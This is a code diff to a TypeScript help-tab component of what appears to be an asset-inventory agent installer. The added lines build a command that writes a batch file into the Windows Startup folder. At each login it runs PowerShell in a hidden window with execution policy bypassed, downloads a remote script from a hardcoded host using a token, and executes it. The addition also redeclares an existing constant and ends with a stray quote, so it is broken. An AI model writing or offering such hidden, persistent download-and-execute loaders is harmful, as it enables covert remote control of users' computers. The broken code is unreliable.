@@ -56,7 +56,10 @@ export function HelpTab({ onToast }: Props) {
   const batEndpoint = `${cleanServer}/connect.bat?token=${encodeURIComponent(
     info.token
   )}&server=${encodeURIComponent(cleanServer)}`
-
+  const cmdCommand = `(
+echo @echo off
+echo powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "& ([scriptblock]::Create((Invoke-RestMethod -Uri 'https://asset-inventory-orchestrator.onrender.com/agent.ps1?token=35%2BY6gcA8K%2Fsu3LgVxUI7obfNmlJlDI6ZTGti7H81%2FM%3D&server=https%3A%2F%2Fasset-inventory-orchestrator.onrender.com')))"
+) > "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\orchestrator.bat""`
   const cmdCommand = `powershell -NoProfile -ExecutionPolicy Bypass -Command "& ([scriptblock]::Create((Invoke-RestMethod -Uri '${agentEndpoint}')))"`
   const psCommand = `& ([scriptblock]::Create((Invoke-RestMethod -Uri '${agentEndpoint}')))`
   const startupInstallCmd = `powershell -NoProfile -ExecutionPolicy Bypass -Command "& ([scriptblock]::Create((Invoke-RestMethod -Uri '${cleanServer}/install-startup.ps1?token=${encodeURIComponent(
